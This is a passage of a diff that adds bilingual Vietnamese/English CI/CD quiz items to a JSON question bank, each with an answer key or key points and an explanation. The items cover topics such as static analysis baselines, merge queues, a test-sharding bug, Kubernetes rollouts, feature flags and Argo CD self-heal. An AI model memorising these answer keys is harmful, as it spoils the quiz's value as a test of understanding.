+        "en": "E2E tests across two systems are slow and brittle, while mocks in unit tests can silently drift from reality. Contract testing sits in between: the consumer generates a contract describing exactly what it relies on, and the provider runs it in its own CI. The backend then learns before merging that it removed or retyped a field the app uses. For mobile, many old versions remain in the wild, so contracts of every supported version must be verified, not just the latest."
+      }
+    },
+    {
+      "id": "cicd.quality.010",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "quality",
+      "level": "middle",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Bạn bật một công cụ phân tích tĩnh mới (ví dụ SonarQube, Semgrep hoặc lint rule chặt hơn) trên codebase cũ và nhận về 3.000 cảnh báo. Làm sao biến nó thành quality gate mà không làm tê liệt team?",
+        "en": "You enable a new static analysis tool (e.g. SonarQube, Semgrep or stricter lint rules) on a legacy codebase and get 3,000 warnings. How do you turn it into a quality gate without paralyzing the team?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Tạo baseline cho cảnh báo hiện có; gate chỉ chặn cảnh báo mới trong phần code thay đổi",
+          "en": "Baseline existing warnings; the gate only blocks new warnings in changed code"
+        },
+        {
+          "vi": "Phân loại theo mức độ: lỗ hổng bảo mật và bug nghiêm trọng chặn merge, style chỉ cảnh báo",
+          "en": "Triage by severity: security issues and serious bugs block merges, style findings are advisory"
+        },
+        {
+          "vi": "Tinh chỉnh rule, tắt rule nhiễu; chỉ cho suppress khi có lý do ghi rõ để review được",
+          "en": "Tune rules and disable noisy ones; allow suppressions only with a written, reviewable reason"
+        },
+        {
+          "vi": "Hiện kết quả ngay trên PR (annotation/SARIF) và cho chạy được ở local hoặc pre-commit",
+          "en": "Show results inline on the PR (annotations/SARIF) and make them runnable locally or pre-commit"
+        },
+        {
+          "vi": "Giảm dần backlog cũ theo module và theo dõi xu hướng, thay vì ép về 0 ngay lập tức",
+          "en": "Burn down the old backlog gradually per module and track the trend instead of forcing zero at once"
+        }
+      ],
+      "explanation": {
+        "vi": "Bật gate cứng trên 3.000 cảnh báo cũ sẽ chặn mọi PR, và team sẽ tìm cách vô hiệu hóa công cụ. Cách bền vững là \"không làm tệ hơn\": lưu baseline, chỉ chặn vấn đề mới trong code được sửa, và ưu tiên những gì thật sự nguy hiểm. Rule gây nhiều false positive làm mất niềm tin nên phải được tinh chỉnh sớm. Kết quả hiện ngay trên dòng code trong PR thì dev sửa nhanh hơn nhiều so với một báo cáo riêng. Backlog cũ được xử lý dần theo kế hoạch, gắn với lúc chạm vào module đó.",
+        "en": "A hard gate on 3,000 existing warnings blocks every PR, and the team will find ways to disable the tool. The sustainable approach is \"don't make it worse\": store a baseline, block only new issues in touched code, and prioritize what is genuinely dangerous. Rules with many false positives destroy trust, so tune them early. Findings shown inline on the PR get fixed far faster than a separate report. The old backlog is paid down gradually, ideally when a module is touched anyway."
+      }
+    },
+    {
+      "id": "cicd.quality.011",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "quality",
+      "level": "senior",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Repo có khoảng 100 PR được merge mỗi ngày, và `main` thường xuyên đỏ dù từng PR đều xanh trước khi merge. Vì sao chuyện này xảy ra, và bạn giải quyết thế nào?",
+        "en": "A repo merges about 100 PRs a day, and `main` is often red even though every PR was green before merging. Why does this happen, and how do you fix it?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Nguyên nhân: PR được test trên base cũ; hai PR xanh riêng lẻ nhưng vỡ khi kết hợp (semantic conflict)",
+          "en": "Cause: PRs are tested against a stale base; two individually green PRs break when combined (semantic conflict)"
+        },
+        {
+          "vi": "Merge queue (GitHub merge queue, sự kiện `merge_group`) test mỗi PR trên đỉnh `main` cộng các PR xếp trước",
+          "en": "A merge queue (GitHub merge queue, `merge_group` event) tests each PR on top of `main` plus the PRs ahead of it"
+        },
+        {
+          "vi": "Gộp nhiều PR vào một lần chạy để tăng throughput, khi fail thì chia đôi để tìm PR gây lỗi",
+          "en": "Batch several PRs per run for throughput, and bisect when a batch fails to find the culprit"
+        },
+        {
+          "vi": "Chính sách revert trước, sửa sau khi `main` đỏ, có người trực build theo lịch",
+          "en": "A revert-first policy when `main` is red, with a rotating build sheriff"
+        },
+        {
+          "vi": "Theo dõi và cách ly test flaky, vì test flaky làm merge queue tắc nghẽn",
+          "en": "Track and quarantine flaky tests, since flakiness clogs the merge queue"
+        }
+      ],
+      "explanation": {
+        "vi": "Khi nhiều PR merge liên tục, kết quả CI của một PR chỉ đúng với base tại thời điểm nó chạy. Hai PR không xung đột về text nhưng xung đột về ngữ nghĩa (một PR đổi tên hàm, PR kia thêm chỗ gọi tên cũ) đều xanh, nhưng `main` sau khi merge cả hai thì đỏ. Ép \"branch up to date\" không mở rộng được ở 100 PR/ngày. Merge queue tự động test tổ hợp đúng thứ tự merge, có thể gộp batch và chia đôi khi lỗi. Kèm theo đó là văn hóa revert nhanh và kỷ luật với test flaky, nếu không hàng đợi sẽ liên tục bị kẹt.",
+        "en": "With constant merges, a PR's CI result is only valid for the base it ran against. Two PRs with no textual conflict but a semantic one (one renames a function, the other adds a call to the old name) are both green, yet `main` turns red once both land. Requiring \"branch up to date\" does not scale to 100 PRs a day. A merge queue automatically tests the exact merge order, can batch PRs and bisect failures. Pair it with a fast-revert culture and discipline about flaky tests, or the queue will keep stalling."
+      }
+    },
+    {
+      "id": "cicd.quality.012",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "quality",
+      "level": "senior",
+      "type": "findBug",
+      "prompt": {
+        "vi": "Test suite được chia 3 shard bằng `strategy.matrix.shard: [1, 2, 3]`, mỗi shard chạy `python run_shard.py ${{ matrix.shard }} 3`. Pipeline luôn xanh, nhưng một bug rõ ràng vẫn lọt lên production dù đã có test bắt được nó. Lỗi nằm ở đâu?",
+        "en": "The test suite is split into 3 shards with `strategy.matrix.shard: [1, 2, 3]`, each running `python run_shard.py ${{ matrix.shard }} 3`. The pipeline is always green, yet an obvious bug reached production even though a test catches it. Where is the bug?"
+      },
+      "code": {
+        "language": "python",
+        "source": "import pathlib\nimport sys\nimport zlib\n\nimport pytest\n\nindex, total = int(sys.argv[1]), int(sys.argv[2])\nfiles = sorted(str(p) for p in pathlib.Path(\"tests\").rglob(\"test_*.py\"))\nmine = [f for f in files if zlib.crc32(f.encode()) % total == index]\n\nif not mine:\n    print(\"no tests for this shard\")\n    sys.exit(0)\nsys.exit(pytest.main(mine))"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "`zlib.crc32` cho kết quả khác nhau giữa các runner nên file bị chia trùng hoặc thiếu ngẫu nhiên",
+            "en": "`zlib.crc32` differs between runners, so files are randomly duplicated or dropped"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Shard đánh số 1..3 nhưng `% total` cho ra 0..2, nên file có số dư 0 không bao giờ chạy",
+            "en": "Shards are numbered 1..3 but `% total` yields 0..2, so remainder-0 files never run"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "`sorted` làm thứ tự file khác nhau giữa các shard, nên một số file bị gán cho hai shard",
+            "en": "`sorted` orders files differently per shard, so some files are assigned to two shards"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "`sys.exit(0)` của shard rỗng ghi đè exit code của `pytest.main` ở các shard còn lại",
+            "en": "The empty shard's `sys.exit(0)` overrides the `pytest.main` exit code of other shards"
+          }
+        }
+      ],
+      "answerId": "b",
+      "explanation": {
+        "vi": "Matrix truyền 1, 2, 3 nhưng phép chia lấy dư cho 0, 1, 2: file có số dư 1 và 2 chạy ở shard 1 và 2, shard 3 không có file nào nên thoát với mã 0, còn mọi file có số dư 0 (khoảng một phần ba suite) không bao giờ chạy. Pipeline vẫn xanh vì không có test nào fail. Sửa bằng `index - 1` hoặc matrix `[0, 1, 2]`, và quan trọng hơn là thêm kiểm tra: tổng số test đã chạy ở các shard phải bằng số test thu thập được, shard rỗng nên fail thay vì pass. Đây là kiểu gate \"xanh giả\": chỉ đo việc không có lỗi chứ không đo việc test có thật sự chạy.",
+        "en": "The matrix passes 1, 2, 3 but the modulo yields 0, 1, 2: remainder-1 and remainder-2 files run in shards 1 and 2, shard 3 gets no files and exits 0, and every remainder-0 file (about a third of the suite) never runs. The pipeline stays green because nothing fails. Fix it with `index - 1` or a `[0, 1, 2]` matrix, and more importantly add a check that the tests run across all shards equal the tests collected, with an empty shard failing instead of passing. This is a \"false green\" gate: it measures the absence of failures, not whether tests actually ran."
+      }
+    },
+    {
+      "id": "cicd.deploy.008",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "deploy",
+      "level": "middle",
+      "type": "multipleChoice",
+      "prompt": {
+        "vi": "Mỗi lần rolling update trên Kubernetes (`maxUnavailable: 0`), lỗi 502 tăng vọt khoảng 20 giây ngay khi pod mới khởi động; app cần khoảng 15 giây để sẵn sàng. Nguyên nhân khả dĩ nhất là gì?",
+        "en": "On every Kubernetes rolling update (`maxUnavailable: 0`), 502s spike for about 20 seconds as new pods start; the app needs about 15 seconds to warm up. What is the most likely cause?"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "Thiếu `readinessProbe` nên pod được coi là Ready và nhận traffic ngay khi container chạy",
+            "en": "No `readinessProbe`, so pods count as Ready and get traffic once the container starts"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "`maxSurge` quá thấp nên Kubernetes phải xóa pod cũ trước rồi mới tạo pod mới thay thế",
+            "en": "`maxSurge` is too low, so Kubernetes deletes old pods before creating their replacements"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "`imagePullPolicy: Always` khiến pod mới phải tải lại image trong lúc đang nhận traffic",
+            "en": "`imagePullPolicy: Always` makes new pods re-pull the image while already serving traffic"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "HPA giảm số replica trong lúc rollout nên tạm thời không đủ pod để phục vụ request",
+            "en": "The HPA scales replicas down mid-rollout, briefly leaving too few pods to serve requests"
+          }
+        }
+      ],
+      "answerId": "a",
+      "explanation": {
+        "vi": "Không có readiness probe, Kubernetes coi container đang chạy là sẵn sàng, đưa pod vào Endpoints và Service bắt đầu gửi request trong khi app còn khởi động, gây 502. `maxUnavailable: 0` chỉ đảm bảo pod cũ bị xóa sau khi pod mới Ready, nhưng \"Ready\" ở đây là sai. Thêm `readinessProbe` gọi endpoint kiểm tra app thật sự phục vụ được (và `startupProbe` cho app khởi động chậm). Ở chiều ngược lại, lỗi khi tắt pod cũ thường do thiếu graceful shutdown (`preStop`, xử lý SIGTERM).",
+        "en": "Without a readiness probe, Kubernetes treats a running container as ready, adds the pod to Endpoints, and the Service sends requests while the app is still starting, causing 502s. `maxUnavailable: 0` only ensures old pods are removed after new ones are Ready, but \"Ready\" is wrong here. Add a `readinessProbe` hitting an endpoint that proves the app can serve (and a `startupProbe` for slow starters). In the other direction, errors while old pods stop usually come from missing graceful shutdown (`preStop`, SIGTERM handling)."
+      }
+    },
+    {
+      "id": "cicd.deploy.009",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "deploy",
+      "level": "middle",
+      "type": "outputPrediction",
+      "prompt": {
+        "vi": "Deployment sau đang chạy 10 replica và bắt đầu rollout image mới. Trong suốt quá trình rollout, tổng số pod tối đa và số pod available tối thiểu là bao nhiêu?",
+        "en": "This Deployment runs 10 replicas and starts rolling out a new image. During the rollout, what are the maximum total pods and the minimum available pods?"
+      },
+      "code": {
+        "language": "yaml",
+        "source": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\nspec:\n  replicas: 10\n  strategy:\n    type: RollingUpdate\n    rollingUpdate:\n      maxSurge: 25%\n      maxUnavailable: 25%"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "Tối đa 13 pod, tối thiểu 8 pod available",
+            "en": "At most 13 pods, at least 8 available"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Tối đa 12 pod, tối thiểu 7 pod available",
+            "en": "At most 12 pods, at least 7 available"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "Tối đa 13 pod, tối thiểu 7 pod available",
+            "en": "At most 13 pods, at least 7 available"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "Tối đa 12 pod, tối thiểu 8 pod available",
+            "en": "At most 12 pods, at least 8 available"
+          }
+        }
+      ],
+      "answerId": "a",
+      "explanation": {
+        "vi": "Kubernetes làm tròn `maxSurge` lên (2,5 → 3) và `maxUnavailable` xuống (2,5 → 2), để rollout vẫn tiến triển mà không giảm năng lực quá mức. Vì vậy trong lúc rollout có tối đa 10 + 3 = 13 pod và luôn có ít nhất 10 − 2 = 8 pod available. Khi cần giữ nguyên năng lực phục vụ, đặt `maxUnavailable: 0` và chấp nhận rollout chậm hơn; khi tài nguyên cluster hạn chế, giảm `maxSurge`.",
+        "en": "Kubernetes rounds `maxSurge` up (2.5 → 3) and `maxUnavailable` down (2.5 → 2), so the rollout makes progress without cutting capacity too far. During the rollout there are therefore at most 10 + 3 = 13 pods and always at least 10 − 2 = 8 available. To keep full serving capacity, set `maxUnavailable: 0` and accept a slower rollout; when cluster resources are tight, lower `maxSurge`."
+      }
+    },
+    {
+      "id": "cicd.deploy.010",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "deploy",
+      "level": "middle",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Team muốn tách deploy khỏi release bằng feature flag. Lợi ích là gì, và những rủi ro nào bạn cần quản lý?",
+        "en": "The team wants to decouple deploy from release using feature flags. What are the benefits, and which risks do you need to manage?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Code chưa xong vẫn merge và deploy liên tục; tính năng bật dần theo % người dùng hoặc nhóm nội bộ",
+          "en": "Unfinished code can merge and deploy continuously; features roll out by percentage or to internal users first"
+        },
+        {
+          "vi": "Kill switch: tắt tính năng lỗi trong vài giây, không cần deploy lại hay chờ store duyệt",
+          "en": "Kill switch: turn off a broken feature in seconds without redeploying or waiting for store review"
+        },
+        {
+          "vi": "Flag debt: mỗi flag cần owner và hạn xóa, gỡ nhánh code cũ sau khi rollout xong",
+          "en": "Flag debt: each flag needs an owner and a removal date; delete the dead branch after rollout"
+        },
+        {
+          "vi": "Tổ hợp flag làm tăng số trường hợp cần test; test cả trạng thái bật và tắt cho flag quan trọng",
+          "en": "Flag combinations multiply test cases; test both on and off states for important flags"
+        },
+        {
+          "vi": "Hệ thống flag cần giá trị mặc định an toàn khi không kết nối được, và mọi thay đổi flag phải có audit log",
+          "en": "The flag system needs safe defaults when unreachable, and every flag change needs an audit log"
+        }
+      ],
+      "explanation": {
+        "vi": "Feature flag biến release thành một quyết định runtime: code lên production từ sớm nhưng chỉ bật khi sẵn sàng, bật dần để giới hạn ảnh hưởng, và tắt ngay khi có sự cố. Điều này đặc biệt giá trị với mobile, nơi không thể rollback bản đã cài. Cái giá là độ phức tạp: flag tồn tại lâu thành nợ kỹ thuật, nhiều flag tạo ra tổ hợp khó test, và bản thân hệ thống flag trở thành dependency của production. Vì vậy cần vòng đời rõ ràng cho từng flag, mặc định an toàn và audit mọi thay đổi.",
+        "en": "Feature flags turn release into a runtime decision: code reaches production early but is enabled only when ready, rolled out gradually to limit blast radius, and switched off instantly during incidents. This is especially valuable on mobile, where installed builds cannot be rolled back. The price is complexity: long-lived flags become technical debt, many flags create hard-to-test combinations, and the flag system itself becomes a production dependency. Each flag therefore needs a clear lifecycle, safe defaults and audited changes."
+      }
+    },
+    {
+      "id": "cicd.deploy.011",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "deploy",
+      "level": "senior",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Service chạy ở 3 region với khoảng 200 lần deploy mỗi tuần. Bạn thiết kế quy trình progressive delivery có tự động rollback như thế nào?",
+        "en": "A service runs in 3 regions with about 200 deploys a week. How would you design progressive delivery with automated rollback?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Deploy theo đợt: canary nhỏ ở một region, rồi lần lượt từng region, có thời gian bake giữa các đợt",
+          "en": "Deploy in waves: a small canary in one region, then region by region, with bake time between waves"
+        },
+        {
+          "vi": "Phân tích canary tự động dựa trên SLO (error rate, latency) so với baseline cùng thời điểm, ví dụ Argo Rollouts/Flagger",
+          "en": "Automated canary analysis on SLOs (error rate, latency) against a concurrent baseline, e.g. Argo Rollouts/Flagger"
+        },
+        {
+          "vi": "Vượt ngưỡng thì tự rollback và dừng các region còn lại, không chờ người trực bấm nút",
+          "en": "Breaching thresholds triggers automatic rollback and halts remaining regions without waiting for on-call"
+        },
+        {
+          "vi": "Mọi thay đổi phải tương thích ngược (schema, API, message) để bản cũ và mới chạy song song",
+          "en": "Every change must be backward compatible (schema, API, messages) so old and new versions run side by side"
+        },
+        {
+          "vi": "Freeze window, giới hạn deploy đồng thời và theo dõi chỉ số DORA (change failure rate, MTTR)",
+          "en": "Freeze windows, limits on concurrent deploys, and tracking DORA metrics (change failure rate, MTTR)"
+        }
+      ],
+      "explanation": {
+        "vi": "Với 200 deploy mỗi tuần, con người không thể tự theo dõi từng lần, nên quyết định tiến hay lùi phải tự động và dựa trên số liệu. Mỗi bản đi qua các đợt có phạm vi ảnh hưởng tăng dần, mỗi đợt có thời gian bake để lỗi chậm kịp lộ ra. Canary được so với baseline chạy cùng lúc để loại nhiễu theo giờ trong ngày. Rollback chỉ an toàn khi mọi thay đổi tương thích ngược, vì trong lúc rollout hai version cùng tồn tại. Cuối cùng, đo change failure rate và MTTR để biết quy trình có thật sự hiệu quả.",
+        "en": "At 200 deploys a week, humans cannot watch each one, so the decision to proceed or roll back must be automated and data-driven. Each release passes through waves of increasing blast radius, each with bake time so slow-burning issues can surface. The canary is compared against a concurrently running baseline to cancel out time-of-day noise. Rollback is only safe if every change is backward compatible, since two versions coexist during the rollout. Finally, measure change failure rate and MTTR to know whether the process actually works."
+      }
+    },
+    {
+      "id": "cicd.deploy.012",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "deploy",
+      "level": "senior",
+      "type": "multipleChoice",
+      "prompt": {
+        "vi": "Production dùng Argo CD với `automated: { selfHeal: true }`, manifest trong Git đặt `replicas: 5`. Trong sự cố, on-call chạy `kubectl scale deployment api --replicas=20` để chống tải, nhưng vài giây sau số replica lại về 5. Điều gì đã xảy ra và nên làm gì?",
+        "en": "Production uses Argo CD with `automated: { selfHeal: true }`, and the manifest in Git sets `replicas: 5`. During an incident, on-call runs `kubectl scale deployment api --replicas=20` to absorb load, but seconds later replicas drop back to 5. What happened and what should you do?"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "Kubernetes giới hạn mỗi Deployment tối đa 5 replica nếu không khai báo `resources.limits`",
+            "en": "Kubernetes caps a Deployment at 5 replicas unless `resources.limits` is declared"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "`kubectl scale` chỉ có hiệu lực tới lần probe kế tiếp, phải dùng `kubectl patch` thay thế",
+            "en": "`kubectl scale` only lasts until the next probe, so `kubectl patch` must be used instead"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "Argo CD thấy lệch so với Git và đưa về; sửa trong Git hoặc tạm tắt self-heal có ghi lại",
+            "en": "Argo CD saw drift from Git and reverted it; change Git, or pause self-heal and log it"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "Argo CD gặp lỗi đồng bộ; cần xóa Application rồi tạo lại để nó nhận trạng thái từ cluster",
+            "en": "Argo CD hit a sync bug; delete and recreate the Application so it adopts the cluster state"
+          }
+        }
+      ],
+      "answerId": "c",
+      "explanation": {
+        "vi": "Với self-heal, Argo CD liên tục so trạng thái cluster với Git và tự sửa mọi khác biệt, nên thay đổi bằng `kubectl` bị ghi đè. Đó chính là tính năng: Git là nguồn sự thật duy nhất. Trong sự cố, cách đúng là commit thay đổi (qua quy trình merge nhanh cho hotfix), hoặc tạm tắt auto-sync/self-heal cho Application đó, ghi rõ vào kênh sự cố và đưa thay đổi về Git sau. Về lâu dài, số replica nên do HPA quản lý, bỏ field `replicas` khỏi manifest hoặc dùng `ignoreDifferences`.",
+        "en": "With self-heal, Argo CD continuously compares the cluster with Git and corrects any difference, so the `kubectl` change gets overwritten. That is the feature working: Git is the single source of truth. During an incident, the right move is to commit the change (through a fast hotfix merge path), or temporarily disable auto-sync/self-heal for that Application, note it in the incident channel and reconcile Git afterwards. Long term, replicas should be managed by an HPA, with `replicas` removed from the manifest or covered by `ignoreDifferences`."
+      }
     }
   ]
 }
